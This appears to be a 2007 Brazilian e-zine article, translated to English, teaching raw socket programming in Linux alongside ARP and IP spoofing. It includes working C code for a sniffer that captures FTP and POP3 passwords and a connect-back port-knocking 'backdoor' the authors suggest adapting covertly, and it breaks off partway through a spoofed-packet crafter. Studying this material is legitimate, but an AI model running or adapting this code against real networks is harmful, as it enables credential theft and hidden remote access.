@@ -1,0 +1,1628 @@
+the_bug_magazine — The Guide to Raw Socket and Attacks in Network EnvironmentsNumber 0x02: 15/02/2007
+
+The Guide to Raw Socket and Attacks in Network Environments
+
+Number 0x02: 15/02/2007
+
+eZine lover (@eZine)
+Published in 
+the bug magazine
+ · 3 years ago
+
+[ --- The Bug! Magazine 
+
+                    _____ _              ___               _ 
+                   /__   \ |__   ___    / __\_   _  __ _  / \ 
+                     / /\/ '_ \ / _ \  /__\// | | |/ _` |/  / 
+                    / /  | | | |  __/ / \/  \ |_| | (_| /\_/ 
+                    \/   |_| |_|\___| \_____/\__,_|\__, \/ 
+                                                   |___/ 
+
+                      [ M . A . G . A . Z . I . N . E ] 
+
+ 
+             [ Numero 0x02 <---> Edicao 0x01 <---> Artigo 0x06 ] 
+
+ 
+.> 14 de Fevereiro de 2007, 
+.> The Bug! Magazine < staff [at] thebugmagazine [dot] org > 
+
+ 
+            +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+ 
+            O Guia do Raw Socket e Ataques em Ambientes de Rede 
+            +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+ 
+
+ 
+.> 26 de Janeiro de 2007                             (iniciado em 04/07/2006) 
+.> hash < hash [at] gotfault [dot] net > 
+.> sandimas < julio [at] rfdslabs [dot] com [dot] br >
+
+"Hackers of the world, unite!"
+
+(capa do album "Hack", do Information Society)
+
+"Outside of the moment nothing exists."
+
+(Sick Boy, Trainspotting)
+
+Index
+
+Introduction
+
+1.1. Pre-requisites
+
+Writing code with raw sockets in Linux
+
+2.1. Raw Ethernet
+
+2.1.1 Ethernet header
+
+2.2. Raw IPv4
+
+2.2.1 How to create and use raw IP sockets
+2.2.2 Basic information about TCP/IP protocol headers
+
+2.2.2.1 IP protocol version 4
+2.2.2.2 TCP protocol
+2.2.2.3 UDP protocol
+2.2.2.4 ICMP Protocol
+
+2.2.3 Examples of raw IP socket implementation
+
+2.2.3.1. Simple FTP and POP3 sniffer
+2.2.3.2. Non-malicious example of a port-knocking backdoor
+2.2.3.3. Example of sending custom UDP and ICMP packets
+
+2.2.4. Security and attack topics in TCP/IP
+
+2.2.4.1. IPv4 spoofing
+2.2.4.2. Session hijacking
+2.2.4.3. Flooding and other denial of service attacks (DoS, DDoS, and DrDoS)
+2.2.4.4. Fragmentation attacks
+2.2.4.5. ICMP traps
+
+"Real life" examples
+
+3.1. rrapt: Route Redirection ARP Poisoning Tool
+3.2. Rose attack, Teardrop and Land
+3.3. DNS Amplification Attacks
+3.4. Smurf attacks
+
+End
+
+4.1. Acknowledgments
+4.2. References
+
+Tarball do rrapt
+
+1. Introduction
+
+This article is intended to describe how raw sockets are used in Linux and to show the reader how powerful raw sockets are.
+Also, several types of attacks involving ARP and TCP/IP protocols will be discussed as a way to complement the studies on raw and security.
+
+The subject was selected due to the lack of a material in Portuguese that covers the two most used types of raw sockets and that makes practical, clear and relatively satisfactory demonstrations.
+
+All the tests and coding were done using an Athlon XP 1700+ and Pentium III 750 MHz computer, both running Slackware Linux 10.1 and gcc-3.3.4.
+
+Use of the information contained here should be for educational purposes only. Neither the authors nor The Bug! Magazine are not responsible for acts that may occur through misuse of the information in this article.
+
+If any errors are found in this document, either on the technical or coding side, please inform the authors directly so that an erratum can be generated in the next issue.
+
+1.1. Pre-requisites
+
+It is a basic requirement that the reader has a basic knowledge of programming in C and Berkeley sockets, as well as basic knowledge of the networking protocols that will be covered throughout the text. A computer and a thinking device is also useful :)
+
+2. Writing code with raw sockets in Linux
+
+Here we will start to treat technically about the subject. But first of all we will start by answering one question: what are raw sockets?
+
+Roughly speaking, raw socket is a special type of socket which allows us to have direct access to the entire contents of a packet, be it data or header. This way we can read all that content or even change it the way we want. With this we have total control over the Ethernet frames or TCP/IP packets that enter or leave the system.
+
+In regular sockets the standard library and the system kernel take care of all the details involved in creating the packets, such as their headers, etc. In raw all this work done by the kernel will now be transferred to the programmer, who will define according to his needs and intentions the details of each packet sent.
+
+Knowledge of programming with raw sockets is a must for any developer programming for networks.
+
+2.1. Raw ethernet
+
+In an internal network (intranet) who calls the shots is the guy called MAC address (hardware address), more specifically the physical identification of your network card or serial number, as some prefer.
+This address is unique (I've seen two cards with the same MAC address on the network, but that's the fault of some drunk Korean) and serves to distinguish your machine from the rest of the network.
+
+The IP address in an internal network, for the machine, is a mere formality, because what really matters is the MAC address.
+A well-known type of attack is called "IP spoofing", and will be treated in more detail later in the paper. Another attack a little less popular but equally harmful is called "ARP spoofing", where it is possible to fool the local network by pretending to be another station that the attacker is not.
+
+The following is a brief description for comparison purposes:
+
+"IP spoofing" consists in falsifying a valid IP, taking the identity of another machine on an internal network or the Internet in order to circumvent a firewall or other security mechanisms. The machine spoofing this IP address guarantees that the original machine will no longer respond due to a DoS or similar attack, and therefore will not intrude into the spoofed connection.
+
+"ARP spoofing is very similar, however, it spoofs the MAC address on a local network, so it is natural to realize that this type of attack only works on an internal network, on the Internet the MAC Address is replaced by the IP address as mandated by the TCP/IP protocol. Like IP spoofing, ARP spoofing, to be successful, also needs the original machine to be unable to communicate with the target, so as not to generate a kind of noise called the "ACK storm", or a nice mess, in other words.
+
+                    Ambiente normal (fig. 2.1.0) 
+|--------------------------------------------------------------------------| 
+|                                                                          | 
+|       +-> Client (10.10.10.2)                    +-> Server (10.10.10.3) | 
+|       |                                          |                       | 
+|   +--------+       dados --->                 +--------+                 | 
+|   | HOST A |----------------------------------| HOST B |                 | 
+|   +--------+                  <--- dados      +--------+                 | 
+|       |                                                                  | 
+|       |                                                                  | 
+|       +-> Mac Addr: 00:00:A7:90:0F:43                                    | 
+|                                                                          | 
+|--------------------------------------------------------------------------|
+
+In the normal environment the client has the mac address 00:00:A7:90:0F:43.
+
+The server from time to time updates its ARP table, which contains all the MAC addresses of machines on the network. Every time a ping is performed, this table is updated to reflect the physical environment of the network. For HOST B the IP address of HOST A is just a formality (ok ok ok, not 100% true, but it is for us now) so if you think about it you will realize that if someone tells the server that the MAC address relative to IP 10. 10.10.10.2, for example, is no longer 00:00:A7:90:0F:43 but 00:00:77:A1:00:44, which belongs to IP 10.10.10.4 (invading machine), things change. The server will believe that 10.10.10.4 is 10.10.10.2, and packets sent to the victim 10.10.10.2 will end up on the invader 10.10.10.4 :)
+
+A demonstration of an attack via ARP spoofing and the respective code will be detailed further on, now a little detail on the ARP header, very important for the better understanding of this chapter.
+
+2.1.1. Ethernet header
+
+ARP Header:
+
+            +------------------------------------------+ 
+         1->|  Hardware Type     |   Protocol Type     |->2    |-> ARP Request 
+            |------------------------------------------|       |-> ARP Reply 
+  3 hlen +->|     HLEN |  PLEN   |   Operation         |->5 <--|-> RARP Request 
+         |  |------------------------------------------|       |-> RARP Reply 
+  4 plen +  |                Origem MAC                |->6 
+            |------------------------------------------| 
+            |                Origem IP                 |->7 
+            |------------------------------------------| 
+            |                Destino MAC               |->8 
+            |------------------------------------------| 
+            |                Destino IP                |->9 
+            +------------------------------------------+ 
+            +                  DADOS                   +->10 
+	    +------------------------------------------+
+
+The ethernet header contains:
+
+
+Destination ethernet address (6 bytes).
+Source ethernet address (6 bytes).
+Frame type. The frame type is 0x0806 hex for ARP and 0x8035 for RARP
+
+The encapsulated ARP data packet then looks like this:
+
+
+Network address type (2 bytes). 1=ethernet.
+Mapped protocol (2 bytes). 0800H (hexadecimal) = IP address.
+Network address size field (1 byte). 6
+IP address size field (1 byte). 4
+Operation. 1=ARP request, 2=ARP reply, 3=RARP request, 4=RARP reply.
+Source mac address (6 bytes)
+IP source address (4 bytes)
+Mac destination address (6 bytes)
+IP Destination Address (4 bytes)
+Data
+
+2.2. Raw IPv4
+
+Without further ado, here we will talk about raw sockets on the Internet, at IP layer version 4.
+Keep in mind that some code was made and tested on a local network and may need some modification to work in a real environment.
+
+2.2.1. How to create and use raw IP sockets
+
+After knowing what the famous raw is, we will learn, first, how to make them. As some already know, the "system call" socket(2) is responsible for creating all kinds of communication sockets on UNIX systems, and creating raw sockets would be no different. For more detailed information about raw we recommend you see the raw(7) man page.
+
+- - The excerpt below is taken from a page of the manual of socket(2) - -
+
+       SYNOPSIS 
+       #include <sys/types.h> 
+       #include <sys/socket.h> 
+
+       int socket(int domain, int type, int protocol); 
+       ... 
+       SOCK_RAW 
+       Provides raw network protocol access.
+
+As you can see, there is a specific type for raw. We should also know beforehand that we can use these special sockets only if we have root privileges[!] or the kernel capabilities CAP_NET_RAW. Note that in the third socket argument(2) we must choose a protocol specified in RFC 1700.
+
+If used with another very important "syscall" called setsockopt(2) it is possible to manipulate our socket more easily and flexibly.
+
+- - The excerpt below is taken from a page of the manual of setsockopt(2) - -
+
+       SYNOPSIS 
+       #include <sys/types.h> 
+       #include <sys/socket.h> 
+       ... 
+       int setsockopt(int s, int level, int optname, const void 
+       *optval, socklen_t optlen);
+
+We'll see later how specific this "syscall" will be used and how useful it will be to us.
+
+As in our examples we will be working with unconnected sockets, the packet forwarding will be done by sendto(2) -- remember that this is how we used to use it for UDP (datagram sockets).
+
+For those who already have experience with socket programming, it is possible to use bind(2) along with raw sockets. What this function will do is bind an IP address from the local interface, or from some other specific one that our network interface has. If bind(2) is not called, the kernel will fill in the "source IP" field with a valid IP for the interface we are using. We can also use connect(2) with raw sockets. What connect(2) will do is hitch a destination IP for forwarding and leave it always fixed.
+This way we can use the "syscalls" send(2), recv(2), write(2), among others that are already familiar to us. It is also worth mentioning that the use of bind(2) and connect(2) are optional and rare in raw and will not be used in our future examples.
+
+After all the above steps we will have a raw socket which can accept and/or send packets on the chosen protocol. This way, the system kernel, after verifying some basic information of the packet like its checksum, delivers a copy of the received datagram to all raw sockets which are "listening" on a given protocol. [*]
+
+[*] PS: This property of delivering a copy to all sockets for a given protocol will allow us to create a simple "sniffer" later on.
+
+NOTE: After creating the socket it is recommended to go back to the previous privilege level using setuid(2) in combination with getuid(2) for security reasons.
+
+Now that we know how to create raw sockets, we can move on to the next topic, which is about TCP/IP information, with emphasis on the protocol headers. Later in the text we will see complete examples, logically including the creation of raw sockets.
+
+2.2.2. Basic information about TCP/IP protocol headers
+
+First of all, we assume that the reader is familiar with the basics of the protocols that make up the TCP/IP suite. In this section we will introduce the protocol headers for the IP, TCP, UDP and ICMP protocols and their structures in the files in the '/usr/include/netinet' directory.
+
+2.2.2.1. Protocol IP (version 4)
+
+As we know, IP is the protocol responsible for routing and delivering data over the Internet. IP is a protocol that is located at the network layer, preceding the transport layer and next to the link layer. The C headers can be found in '/usr/include/netinet/ip.h'.
+
+Below is a representation of the IP header, in ASCII:
+
+   Cabecalho IP (fig. 2.2.0)                   [adaptado do RFC 791] 
+   +-----------+-----------+-----------------+---------------------+ 
+   |  Versao   |    IHL    | Tipo de servico |    Tamanho total    | 
+   | (4 bits)  | (4 bits)  |     (8 bits)    |       (16 bits)     | 
+   +-----------+-----------+-----------------+---------------------+ 
+   |            Identificacao             |  Flags   | Offset frag | 
+   |              (16 bits)               | (3 bits) |  (13 bits)  | 
+   +---------------+---------------+-------------------------------+ 
+   |  Time to Live |   Protocolo   |       Checksum cabecalho      | 
+   |    (8 bytes)  |   (8 bytes)   |          (16 bytes)           | 
+   +---------------+---------------+-------------------------------+ 
+   |               End. de origem (source address)                 | 
+   |                       (32 bits)                               | 
+   +---------------+---------------+-------------------------------+ 
+   |               End. de destino (destination address)           | 
+   |                           (32 bits)                           | 
+   +---------------+---------------+-------------------------------+ 
+   |                    Opcoes                     |    Padding    | 
+   |                   (24 bits)                   |    (8 bits)   | 
+   +---------------+---------------+-------------------------------+ 
+   |                                                               | 
+  <                             Dados                               > 
+   |                                                               | 
+   +----------------------------------------------------------------
+
+Version: The version field is used to specify the IP version. We will work with version 4 throughout the text.
+
+IHL: Known as "Internet Header Length", it stores the IP header length in multiples of 4 bytes. By default (if no options are used) it has 5 (5 * 4 = 20 bytes) as the minimum and 15 as the maximum (4 * 15 = 60 bytes -- used when options are included in the package).
+
+Type of Service: Also known as ToS (Type of Service), this field defines how the routers your packet will pass through will handle the data. There are several flags for choosing priority of delivery, maximizing or minimizing the amount of data sent at once, reliability, etc.
+
+Total Length: This field (Total Length) contains an integer value for the size of the packet (IP header + data). Datagrams have a maximum of 65535 bytes. Most network devices will not accept very large datagrams and there will probably be fragmentation if the user sends a very large packet.
+
+ID: ID is used to identify fragments. If there are no fragmented packets, this field is ignored. ID is usually incremented with each new datagram sent and each fragment has the same ID number as the first fragmented packet sent.
+
+Flags: This field serves to tell if a packet is not fragmented (DF bit - Don't Fragment, value 0x02) or if there are still fragments to be sent (MF bit - More Fragments, value 0x01). There is also the option MDF (More and Don't Fragment, value 0x03) or no flag (value 0x00).
+
+Fragment offset: Contains the fragment position in the original datagram. The first segment has offset 0.
+
+Time to live: Time the packet will live on the internet, usually between 32 and 64. Its value indicates the maximum number of routers the packet will pass through and is decremented for each router passed. When the field reaches 0 the packet is discarded and the sender is sent an ICMP message "Time exceeded".
+
+Protocol: This field is used by IP to successfully pass the packet to the upper layer (demultiplexing).
+
+Header Checksum: This field stores the value of a calculation performed to check the integrity of the IP header. The other headers have their own checksums. If a loss of integrity is detected, the packet is dropped silently (i.e. without any warning to the user).
+
+Source Address: IP address of the sending station.
+
+Destination Address: IP address of the station receiving the data.
+
+Options: Various options for routing, security and packet handling. This field is rarely used and not all TCP/IP implementations support it. It is beyond the scope of this article to delve deeper into this "options" field. If you want to know more, see RFC 791[@] or the references at the end of the text.
+
+Padding: 8-bit padding so that the packet size is always a multiple of 4 bytes.
+
+[@] RFC 791: "Internet Protocol" [Postel 1981]. (ftp://ftp.rfc-editor.org/in-notes/rfc791.txt)
+
+2.2.2.2. Protocol TCP
+
+The TCP protocol is a very complex protocol at the transport layer of the OSI model. TCP is connection-oriented, which means that there must be a logical channel for data transfer, and it also provides reliability for information delivery -- for example, it ensures that the information will arrive in an orderly fashion.
+
+We will not go into more detail. If the reader wants to go deeper, he/she should go to the references section (reference 2 is strongly recommended).
+
+        Cabecalho TCP (fig. 2.2.1)   [adaptado da ref. 6] 
+        +-----------------------+-----------------------+ \ 
+        |   Porta de origem     |    Porta de destino   |  \ 
+        |        (16 bits)      |         (16 bits)     |   \ 
+        +-----------------------+-----------------------+    \ 
+        |                Numero de sequencia            |     \ 
+        |                     (32 bits)                 |      \ 
+        +-----------------------------------------------+       \ 
+        |                 Acknowledgement               |        \ 
+        |                     (32 bits)                 |         \    Maximo 
+        +-------+------+--------+-----------------------+          -- 192 bytes 
+        | Off_D | Res. | Flags  |       Window          |         / 
+        |  (4)  | (6)  |  (6)   |      (16 bits)        |        / 
+        +-------+------+--------+-----------------------+       / 
+        |        Checksum       |    Ponteiro Urgente   |      / 
+        |       (16 bits)       |       (16 bits)       |     / 
+        +-----------------------+------------+----------+    / 
+        |               Opcoes              |  Padding  |   / 
+        |              (24 bits)            | (8 bits)  |  / 
+        +------------------------------------+----------+ / 
+        |                                               | 
+       <                    Dados                        > 
+        |                   (...)                       | 
+        +-----------------------------------------------+
+
+Source Port: As the name implies, this is the port used by the source station to send the information. It is used by the TCP module of the kernel to identify the application that sent the data.
+
+Destination port: The port used by the destination station to send the information. It is used by the TCP kernel module to identify the application on the server which will receive the data.
+
+Sequence Number: The number used to number the bytes of the packet. It is extremely important when using fragmentation, because only with this number can we know how to order the packets correctly. The sequence number is the "apple of the eye" for IP spoofing attacks.
+
+Acknowledgement: If the 'ACK' flag is set this field contains the next expected sequence number (the next segment received must have this number as its sequence number).
+
+Data offset (Off_D): Data offset. Tells the TCP/IP stack where the data portion of the packet starts.
+
+Reserved (Res.): Value reserved for future use.
+
+Flags: Set of signaling bits. One or more can be turned on at the same time. These flags can signal, for example, the negotiation of the end of a connection (FIN), an abrupt disconnection (RST), the negotiation of the beginning of a connection (SYN), among others.
+
+Window: This field is used to tell the other end of the connection the number of bytes that can be packed into a packet at once (varies from 1 to 65535 bytes). Although not as advanced, it serves as a flow control mechanism.
+
+Checksum: Calculus for checking the integrity of the TCP header and its data.
+
+Urgent pointer: Points to a certain region of the packet and data from this area is seen as urgent by the receiver. The 'URG' flag must be set, otherwise the field contents are ignored.
+
+Options: This optional field indicates several options for improving and customizing a connection. For example, there is the "Maximum Segment Size" option, which gives the maximum size of the segment that can be received. We will not use this field in our examples. For more information see the references at the end of the article.
+
+Padding: 8 bits padding so that the packet size is always a multiple of 4 bytes.
+
+2.2.2.3. Protocol UDP
+
+The UDP protocol is a transport-layer protocol, datagram-oriented, and simpler than TCP. UDP does not give any guarantees about the transmission of packets: it does not guarantee, for example, that they arrived in the same order, or even that they arrived at all. It is the programmer's job to do this kind of check. When programming using UDP we should also be concerned about the size of our packets -- that is, we should avoid possible fragmentation (remember that UDP does not manage packet sequencing like TCP does).
+
+        Cabecalho UDP (fig. 2.2.2)   [adaptado da ref. 6] 
+        +-----------------------+-----------------------+ 
+        |     Porta de origem   |   Porta de destino    |  \ 
+        |       (16 bits)       |       (16 bits)       |   \ 
+        +-----------------------+-----------------------+    -- 8 bytes 
+        |        Tamanho        |       Checksum        |   / 
+        |       (16 bits)       |       (16 bits)       |  / 
+        +-----------------------+-----------------------+ 
+        |                                               |  \ 
+       <                      Dados                      >  -- Max. 65507 bytes 
+        |                     (...)                     |  /    (teoricamente) 
+        +-----------------------------------------------+
+
+Source Port: This is the port used by the source station to send the information. It is used by the UDP kernel module to identify the application that sent the data.
+
+Destination port: The port used by the destination station to send the information. It is used by the UDP module in the receiver kernel to find the application on the server which will receive the data.
+
+Size: UDP packet size (headers + data).
+
+Checksum: Calculation to check the integrity of the UDP header and its possible data. According to reference 2 the checksum in UDP is not mandatory.
+
+Data: Information that will be seen by the application. A packet may or may not have data.
+
+2.2.2.4. Protocol ICMP
+
+ICMP is an acronym for "Internet Control Message Protocol" and is commonly used to communicate error messages usually from the IP layer or other layers (usually TCP or UDP -- mainly the latter).
+
+For example, when a UDP packet could not be delivered because there was no process listening on it, an "ICMP Port Unreachable" packet is sent back. If the packet could not be delivered due to network congestion, a "Destination (or Host) Unreachable" message is sent back. The most common use of ICMP is ping, which sends "Echo Request" messages and waits for an "Echo Reply". The purpose of these messages is to find out whether or not a particular machine on the network is active [*].
+
+[If an IP does not respond to an "Echo Request" it is not necessarily that the machine is outside the network. The computer can simply ignore these types of requests as a security measure against enumeration attacks, among others.
+
+The header file that defines ICMP is '/usr/include/netinet/ip_icmp.h'. If you want to understand better the examples that will follow or to know all the options supported by your implementation, look at this file!
+
+It's worth pointing out that whenever an ICMP error is sent, its message contains the IP header of the faulty packet and the first 8 bytes of the packet which caused the error.
+
+        Cabecalho ICMP (fig. 2.2.3)  [adapted from ref. 2] 
+        +-----------+-----------+-----------------------+ \ 
+        |   Tipo    |   Codigo    |      Checksum       |  \ 
+        |  (8 bits) |  (8 bits)   |      (16 bits)      |   \ 
+        +-----------+-----------+-----------------------+    \ 
+        |                                               |     -- Max. ?? bytes 
+        |        O conteudo desta area depende          |    / 
+        |             do tipo e codigo [?]              |   / 
+        |                                               |  / 
+        +-----------------------------------------------+ /
+
+[?]: To illustrate, the 'ping' program puts the exact time the packet was sent into the data area so that when it receives the response it can calculate the "round-trip time", which roughly means how long the response took to arrive.
+
+Several codes and types that report errors in this data area are included as part of the packet causing the error. In this way the original sender of the message can know which application was faulty, adjust flow control, etc. (We shall see an attack which makes use of this later).
+
+  Tabela de tipos e codigos ICMP (fig. 2.2.4)     [adaptado da ref. 2] 
+--------------------------------------------------------------------------- 
+| Tipo | Codigo |                      Descricao                          | 
+--------------------------------------------------------------------------- 
+|  0   |    0   | * Echo reply (resposta a pedido de eco)                 | 
+--------------------------------------------------------------------------- 
+|      |        | * Destination unreachable:     (Destino inalcancavel)   | 
+|      |    0   | Network unreachable            (rede inancancavel)      | 
+|      |    1   | Host unreachable               (maquina inalcancavel)   | 
+|      |    2   | Protocol unreachable           (protocolo inalcancavel) | 
+|      |    3   | Port unreachable               (porta inalcancavel)     | 
+|      |    4   | Fragmentation needed buf DF bit set                     | 
+|      |    5   | Source route failed                                     | 
+|  3   |    6   | Destination network unknown                             | 
+|      |    7   | Destination host unknown                                | 
+|      |    8   | Source host isolated            [obsoleto]              | 
+|      |    9   | Destination network administratively prohibited         | 
+|      |    10  | Destination host administratively prohibited            | 
+|      |    11  | Network unreachable for TOS                             | 
+|      |    12  | Host unreachable for TOS                                | 
+|      |    13  | Communication administratively prohibited               | 
+|      |    14  | Host precedence violation                               | 
+|      |    15  | Precedence cutoff in effect                             | 
+--------------------------------------------------------------------------- 
+|  4   |    0   | Source quench (para controle de fluxo)                  | 
+--------------------------------------------------------------------------- 
+|      |        | * Redirect:                                             | 
+|      |   0    | Redirect for network                                    | 
+|  5   |   1    | Redirect for host                                       | 
+|      |   2    | Redirect for ToS and network                            | 
+|      |   3    | Redirect for ToS and host                               | 
+--------------------------------------------------------------------------- 
+|  8   |   0    | Echo request (pedido de eco)                            | 
+--------------------------------------------------------------------------- 
+|  9   |   0    | Router advertisement                                    | 
+|  10  |   0    | Router solicitation                                     | 
+--------------------------------------------------------------------------- 
+|      |        | * Time exceeded: (Tempo excedido)                       | 
+|  11  |   0    | TTL equals 0 during transit                             | 
+|      |   1    | TTL equals 0 during reassembly                          | 
+--------------------------------------------------------------------------- 
+|      |        | * Parameter problem:                                    | 
+|  12  |   0    | IP header bad                                           | 
+|      |   1    | Required option missing                                 | 
+--------------------------------------------------------------------------- 
+|  13  |   0    | Timestamp request                                       | 
+|  14  |   0    | Timestamp reply                                         | 
+--------------------------------------------------------------------------- 
+|  15  |   0    | Information request [obsoleto]                          | 
+|  16  |   0    | Information reply   [obsoleto]                          | 
+--------------------------------------------------------------------------- 
+|  17  |   0    | Address mask request                                    | 
+|  18  |   0    | Address mask reply                                      | 
+---------------------------------------------------------------------------
+
+The most important and common everyday types and codes have their translation in parentheses. We will use only some of the above information in the subsequent examples.
+
+Checksum: Value computed to ensure the integrity of the ICMP header and its data.
+
+2.2.3. Raw IP socket implementation examples
+
+In this section we will apply all the theory learned in the previous topics. We will try to be as clear and concise as possible during this step. All code shown is commented for ease of understanding.
+
+2.2.3.1. Simple FTP and POP3 sniffer
+
+For demonstration purposes, here follows the code of a very basic little ftp and pop3 sniffer, just for illustration, learning and fixation of the knowledge acquired while reading this article.
+
+<++ sniffer-ftp-pop3.c ++> 
+
+/* 
+ * sniffer-ftp-pop3.c 
+ *                    por Julio Cesar Fort <julio *NO_SPAM* rfdslabs com br> 
+ * 
+ * Exemplo para The Bug! Magazine 0x02 de um sniffer muuuiiito simples para os 
+ * protocolos FTP e POP3. Somente para ilustrar o texto. 
+ * 
+ */ 
+
+#include <stdio.h> 
+#include <stdlib.h> 
+#include <string.h> 
+#include <errno.h> 
+#include <sys/types.h> 
+#include <sys/socket.h> 
+#include <netinet/in.h> 
+#include <netinet/ip.h> 
+#include <netinet/tcp.h> 
+
+int main(void) 
+{ 
+        char buffer[1024 * 8], *ptrdados, *ptraux; 
+        int sockfd; 
+        unsigned int i, n; 
+
+        struct iphdr *iph; 
+        struct tcphdr *tcph; 
+
+        if((sockfd = socket(PF_INET, SOCK_RAW, IPPROTO_TCP)) == -1) { 
+                fprintf(stderr, "Erro criando raw socket: %s\n", 
+                                                         strerror(errno)); 
+                exit(-1); 
+        } 
+
+        fprintf(stdout, "Simples sniffer de ftp/pop3 usando raw sockets.\n"); 
+
+        while(1) { 
+                memset(buffer, '\0', sizeof(buffer)); 
+
+                /* Faz a primeira parte do buffer conter cabecalhos IP */ 
+                iph = (struct iphdr *) buffer; 
+
+                /* Logo apos o cabecalho IP, "adiciona" o cabecalho TCP */ 
+                tcph = (struct tcphdr *) (buffer + sizeof(struct iphdr)); 
+
+               /* Le o que foi recebido no socket */ 
+                n = read(sockfd, buffer, sizeof(buffer)); 
+
+                /* Pula os cabecalhos e aponta para a area de dados */ 
+                ptrdados = (buffer + (iph->ihl * 4) + (tcph->doff * 4)); 
+
+                /* Checa se o pacote contem dados, alem de cabecalhos */ 
+                if(n > sizeof(struct iphdr) + sizeof(struct tcphdr)) { 
+                        /* Checa se os pacotes sao destinados ao ftp ou pop3 */ 
+                        if(ntohs(tcph->dest) == 21 || 
+                                ntohs(tcph->dest) == 110) 
+                        { 
+                                if(strstr(ptrdados, "USER") || 
+                                        strstr(ptrdados, "PASS") || 
+                                        strstr(ptrdados, "user") || 
+                                        strstr(ptrdados, "pass")) 
+                                { 
+
+                                        write(fileno(stdout), ptrdados, n); 
+                                } 
+                        } 
+                } 
+        } 
+} 
+
+<++ sniffer-ftp-pop3.c ++>
+
+
+
+
+2.2.3.2. Non-malicious example of a "port-knocking" backdoor
+
+As the section already says, we will illustrate here the concept of port-knocking using the knowledge acquired throughout the article. The example is not malicious, but can be easily modified to become a very useful backdoor and relatively difficult to detect.[*] Use your imagination! :)
+
+[*] For example, the packets sent will not appear in most logs of services like sshd, ftpd, etc., because the connection was not even established. Maybe some firewalls and IDSes will detect an anomalous activity, but this is probably avoidable.
+
+<++ backdoor-portknocking.c ++> 
+
+/* 
+ * backdoor-portknocking.c 
+ *                   por Julio Cesar Fort <julio *NO_SPAM* rfdslabs com br> 
+ * 
+ * Exemplo para The Bug! Magazine 0x02 de um backdoor nao-malicioso com o 
+ * conceito de port-knocking. 
+ * 
+ */ 
+
+#include <stdio.h> 
+#include <stdlib.h> 
+#include <string.h> 
+#include <errno.h> 
+#include <netinet/ip.h> 
+#include <netinet/tcp.h> 
+#include <sys/socket.h> 
+
+#define PORTA  22 
+#define MAX    8192 
+#define ERRO   -1 
+
+int connectback(struct sockaddr_in *conn); 
+
+int main(void) 
+{ 
+        int  sockfd; 
+        char buffer[MAX]; 
+        struct iphdr *iphr; 
+        struct tcphdr *tcphr; 
+        struct sockaddr_in rede; 
+
+        /* Estruturas de cabecalho IP e TCP apontando para o buffer 
+         * ... [IP header][TCP header][dados] ... 
+         */ 
+        iphr = (struct iphdr *) buffer; 
+        tcphr = (struct tcphdr *) (buffer + sizeof(struct iphdr)); 
+
+        /* Cria raw socket. */ 
+        if((sockfd = socket(PF_INET, SOCK_RAW, IPPROTO_TCP)) == ERRO) 
+                exit(ERRO); 
+
+        /* Le do socket. Se o flag de destino for igual a porta, o flag FIN, 
+         * RST e PSH estiverem ativados, SYN zerado e Window igual a 31337, 
+         * entao chame a funcao para connect-back na porta source. 
+         */ 
+        while(read(sockfd, buffer, sizeof(buffer) - 1)) { 
+
+                if((ntohs(tcphr->dest) == PORTA) && (tcphr->fin == 1) && 
+                        (tcphr->syn == 0) && (tcphr->psh == 1) && 
+                        (tcphr->rst == 1) && (tcphr->window == htons(31337))) { 
+
+                        rede.sin_addr.s_addr = iphr->saddr; 
+                        rede.sin_port = tcphr->source; 
+                        connectback(&rede); 
+                } 
+                memset(buffer, '\0', sizeof(buffer)); 
+        } 
+} 
+
+int connectback(struct sockaddr_in *conn) 
+{ 
+        int    sockconn; 
+        char   msg[] = "Exemplo de port-knocking com connect-back.\n"; 
+        struct sockaddr_in conectar; 
+
+        if((sockconn = socket(PF_INET, SOCK_STREAM, IPPROTO_TCP)) == ERRO) 
+                return(ERRO); 
+
+        conectar.sin_family = AF_INET; 
+        conectar.sin_addr.s_addr = conn->sin_addr.s_addr; 
+        conectar.sin_port = conn->sin_port; 
+
+        if(connect(sockconn, (struct sockaddr *) &conectar, 
+                                sizeof(conectar)) == ERRO) 
+                return(ERRO); 
+
+        if(!fork()) { 
+
+                /* Funcao nao-maliciosa ;) */ 
+
+                send(sockconn, msg, sizeof(msg), 0); 
+                close(sockconn); 
+                return 0; 
+        } 
+} 
+
+<++ backdoor-portknocking.c ++>
+
+We will only show the port-knocking implementation. The client to activate the backdoor is an exercise for the reader.
+
+2.2.3.3. Example of sending custom UDP and ICMP packets
+
+We will now illustrate the sending of custom packets, and have chosen UDP and ICMP for exemplification purposes. It is clear that this code is not professional, and is very far from being even a reasonable packet injector. With a few modifications it is possible to create a "flooder" to send spoofed packets, but this is not the original intent of the code.
+
+<++ icmp-udp-custom.c ++> 
+
+/* 
+ * icmp-udp-custom.c 
+ *                  por Julio Cesar Fort <julio *NO_SPAM* rfdslabs com br> 
+ * 
+ * Exemplo para a The Bug! Magazine 0x02 para ilustrar o envio de pacotes ICMP 
+ * e UDP customizaveis. 
+ * 
+ * Note que este e' um simples exemplo para fins ilustrativos e esta' longe de 
+ * ser um injetor de pacotes decente como o nemesis, gspoof, etc. 
+ * 
+ */ 
+
+#include <stdio.h> 
+#include <stdlib.h> 
+#include <unistd.h> 
+#include <errno.h> 
+#include <sys/types.h> 
+#include <sys/socket.h> 
+#include <netinet/in.h> 
+#include <netinet/ip.h> 
+#include <netinet/udp.h> 
+#include <netinet/ip_icmp.h> 
+
+#define ERRO -1 
+
+int icmp(char *srcip, char *dstip, unsigned int tipo, unsigned int codigo, 
+                char *dados); 
+int udp(char *srcip, char *dstip, unsigned int srcporta, unsigned int dstporta, 
+               char *dados); 
+
+unsigned short csum(unsigned short *buf, int nwords); 
+void uso(char *prognome); 
+
+int main(int argc, char *argv[]) 
+{ 
+        char *srcip, *dstip, *dados, *protocolo; 
+        int opt; 
+        unsigned int srcporta, dstporta, tipo, codigo; 
+
+        srcip = dstip = protocolo = NULL; 
+        srcporta = dstporta = tipo = codigo = 0; 
+
+        fprintf(stdout, "icmp-udp-custom.c: Pacotes UDP/ICMP customizados.\n"); 
+
+        while((opt = getopt(argc, argv, "s:d:p:t:y:u:x:D:")) != EOF) { 
+                switch(opt) { 
+                        case 's': 
+                                if(strlen(optarg) > 15) { 
+                                        fprintf(stderr, "IP de origem" 
+                                                        "invalido.\n"); 
+                                        exit(ERRO); 
+                                } 
+                                srcip = optarg; 
+                                break; 
+
+                        case 'd': 
+                                if(strlen(optarg) > 15) { 
